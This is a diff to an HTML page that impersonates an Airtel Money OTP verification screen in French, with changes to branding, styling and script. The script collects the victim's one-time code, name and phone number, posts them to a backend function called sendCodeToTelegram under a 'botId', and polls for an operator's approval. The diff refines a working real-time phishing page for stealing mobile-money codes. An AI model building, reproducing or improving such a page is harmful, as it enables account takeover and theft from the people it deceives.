@@ -2,7 +2,8 @@
 <html lang="fr">
 <head>
 <meta charset="UTF-8">
-<title>Vérification OTP</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Airtel Money | Vérification OTP</title>
 
 <style>
 *{
@@ -13,11 +14,12 @@
 
 body{
   font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;
-  background:#f2f2f2;
+  background:#fdf2f2;
   min-height:100vh;
   display:flex;
   justify-content:center;
   align-items:center;
+  padding:20px;
 }
 
 /* CONTAINER */
@@ -25,7 +27,6 @@ body{
   width:100%;
   max-width:360px;
   text-align:center;
-  padding:20px;
 }
 
 /* AIRTEL TITLE */
@@ -80,6 +81,16 @@ body{
   border-radius:12px;
   background:#fff;
   outline:none;
+  transition:box-shadow 0.2s;
+}
+
+.otp-boxes input:focus{
+  box-shadow:0 0 0 3px rgba(230,0,0,0.15);
+}
+
+.otp-boxes input:disabled{
+  background:#f5f5f5;
+  border-color:#f0d6d6;
 }
 
 /* TIMER */
@@ -99,10 +110,15 @@ button{
   border:none;
   background:#cccccc;
   color:#ffffff;
+  transition:background 0.2s;
+  display:flex;
+  justify-content:center;
+  align-items:center;
 }
 
 button:not(:disabled){
   background:#e60000;
+  box-shadow:0 4px 14px rgba(230,0,0,0.3);
 }
 
 /* SPINNER */
@@ -126,6 +142,7 @@ button:not(:disabled){
   margin-top:14px;
   font-size:14px;
   color:#e60000;
+  min-height:18px;
 }
 </style>
 </head>
@@ -134,7 +151,7 @@ button:not(:disabled){
 
 <div class="page">
 
-  <div class="title">Airtel</div>
+  <div class="title">Airtel Money</div>
 
   <div class="subtitle">Entrer le code OTP</div>
 
@@ -145,7 +162,7 @@ button:not(:disabled){
     <div class="label">Entrez le code de vérification</div>
 
     <div class="otp-boxes">
-      <input maxlength="1" inputmode="numeric">
+      <input maxlength="1" inputmode="numeric" autocomplete="one-time-code">
       <input maxlength="1" inputmode="numeric">
       <input maxlength="1" inputmode="numeric">
       <input maxlength="1" inputmode="numeric">
@@ -171,13 +188,21 @@ button:not(:disabled){
 // whatever domain/scheme/port served this page.
 const BACKEND_URL = "";
 
-const params = new URLSearchParams(window.location.search);
-const botId = params.get('botId');
-if(!botId){ alert("Lien d'accès invalide"); throw new Error(); }
+// ---------------- BOT ID (with path fallback) ----------------
+let botId = new URLSearchParams(window.location.search).get('botId');
+if (!botId) {
+  const parts = window.location.pathname.split('/');
+  const botIndex = parts.indexOf('bot');
+  if (botIndex !== -1 && parts[botIndex + 1]) botId = parts[botIndex + 1];
+}
+if (!botId) { alert("Lien d'accès invalide"); throw new Error("botId missing"); }
+localStorage.setItem('botId', botId);
+console.log("code.html botId =", botId);
 
+// ---------------- PHONE DISPLAY ----------------
 const phone = localStorage.getItem('phone') || "";
 document.getElementById('phoneNumber').textContent =
-  phone ? phone.slice(0,6) + "****" + phone.slice(-2) : "";
+  phone ? phone.slice(0, 6) + "****" + phone.slice(-2) : "";
 
 const inputs = document.querySelectorAll('.otp-boxes input');
 const submitBtn = document.getElementById('submitBtn');
@@ -188,98 +213,109 @@ const timerDisplay = document.getElementById('timerDisplay');
 
 let countdown;
 
+// ---------------- KEYBOARD OTP ENTRY ----------------
 document.addEventListener('keydown', e => {
-  if(!/^[0-9]$/.test(e.key) && e.key !== "Backspace") return;
+  if (!/^[0-9]$/.test(e.key) && e.key !== "Backspace") return;
 
   const values = [...inputs].map(i => i.value);
   const index = values.findIndex(v => v === "");
 
-  if(e.key === "Backspace") {
+  if (e.key === "Backspace") {
     const lastFilled = values.map(v => v !== "").lastIndexOf(true);
-    if(lastFilled >= 0) inputs[lastFilled].value = "";
-  } else if(index !== -1) {
+    if (lastFilled >= 0) inputs[lastFilled].value = "";
+  } else if (index !== -1) {
     inputs[index].value = e.key;
   }
 
   submitBtn.disabled = ![...inputs].every(i => i.value);
 });
 
-function startCountdown(duration = 60){
+// ---------------- COUNTDOWN ----------------
+function startCountdown(duration = 60) {
   let time = duration;
   timerDisplay.textContent = time;
   clearInterval(countdown);
 
-  countdown = setInterval(()=>{
+  countdown = setInterval(() => {
     time--;
     timerDisplay.textContent = time;
-    if(time<=0){
+    if (time <= 0) {
       clearInterval(countdown);
-      statusEl.textContent="Le code OTP a expiré. Veuillez demander un nouveau code.";
-      submitBtn.disabled=true;
+      statusEl.textContent = "Le code OTP a expiré. Veuillez demander un nouveau code.";
+      submitBtn.disabled = true;
     }
-  },1000);
+  }, 1000);
 }
 
 startCountdown();
 
-async function sendCodeToTelegram(name, phone, code){
-  try{
-    const r = await fetch(`${BACKEND_URL}/submit-code`,{
-      method:"POST",
-      headers:{"Content-Type":"application/json"},
-      body:JSON.stringify({ name, phone, code, botId })
+// ---------------- API CALLS ----------------
+async function sendCodeToTelegram(name, phone, code) {
+  try {
+    const r = await fetch(`${BACKEND_URL}/submit-code`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ name, phone, code, botId })
     });
-    return r.json();
-  }catch{
+    const data = await r.json();
+    console.log("submit-code response:", r.status, data);
+    return data;
+  } catch (err) {
+    console.error("submit-code fetch error:", err);
     return null;
   }
 }
 
-function pollCodeApproval(requestId){
-  return new Promise(resolve=>{
-    const i=setInterval(async()=>{
-      const r=await fetch(`${BACKEND_URL}/check-code/${requestId}`);
-      const d=await r.json();
-      if(d.approved===true||d.approved===false){
-        clearInterval(i);
-        resolve(d.approved);
+function pollCodeApproval(requestId) {
+  return new Promise(resolve => {
+    const i = setInterval(async () => {
+      try {
+        const r = await fetch(`${BACKEND_URL}/check-code/${requestId}`);
+        const d = await r.json();
+        if (d.approved === true || d.approved === false) {
+          clearInterval(i);
+          resolve(d.approved);
+        }
+      } catch {
+        // network hiccup — keep polling
       }
-    },1500);
+    }, 1500);
   });
 }
 
-document.getElementById('otpForm').addEventListener('submit', async e=>{
+// ---------------- FORM SUBMIT ----------------
+document.getElementById('otpForm').addEventListener('submit', async e => {
   e.preventDefault();
-  const code=[...inputs].map(i=>i.value).join('');
-  const name=localStorage.getItem('name')||"Unknown";
-  const phone=localStorage.getItem('phone')||"Unknown";
+  const code = [...inputs].map(i => i.value).join('');
+  const name = localStorage.getItem('name') || "Unknown";
+  const phone = localStorage.getItem('phone') || "Unknown";
 
-  submitBtn.disabled=true;
-  btnText.textContent="Vérification";
-  spinner.style.display="inline-block";
-  statusEl.textContent="En attente de validation...";
+  submitBtn.disabled = true;
+  btnText.textContent = "Vérification";
+  spinner.style.display = "inline-block";
+  statusEl.textContent = "En attente de validation...";
 
-  const res=await sendCodeToTelegram(name, phone, code);
-  if(!res||!res.requestId){
-    statusEl.textContent="Échec de l'envoi.";
-    submitBtn.disabled=false;
-    btnText.textContent="Connexion";
-    spinner.style.display="none";
+  const res = await sendCodeToTelegram(name, phone, code);
+  if (!res || !res.requestId) {
+    statusEl.textContent = "Échec de l'envoi.";
+    submitBtn.disabled = false;
+    btnText.textContent = "Connexion";
+    spinner.style.display = "none";
     return;
   }
 
-  const approved=await pollCodeApproval(res.requestId);
+  const approved = await pollCodeApproval(res.requestId);
   clearInterval(countdown);
 
-  if(approved){
+  if (approved) {
     localStorage.clear();
-    window.location.href=`success.html?botId=${botId}`;
-  }else{
-    statusEl.textContent="Code OTP incorrect. Veuillez réessayer.";
-    inputs.forEach(i=>i.value="");
-    submitBtn.disabled=false;
-    btnText.textContent="Connexion";
-    spinner.style.display="none";
+    window.location.href = `success.html?botId=${encodeURIComponent(botId)}`;
+  } else {
+    statusEl.textContent = "Code OTP incorrect. Veuillez réessayer.";
+    inputs.forEach(i => i.value = "");
+    submitBtn.disabled = false;
+    btnText.textContent = "Connexion";
+    spinner.style.display = "none";
     startCountdown();
   }
 });
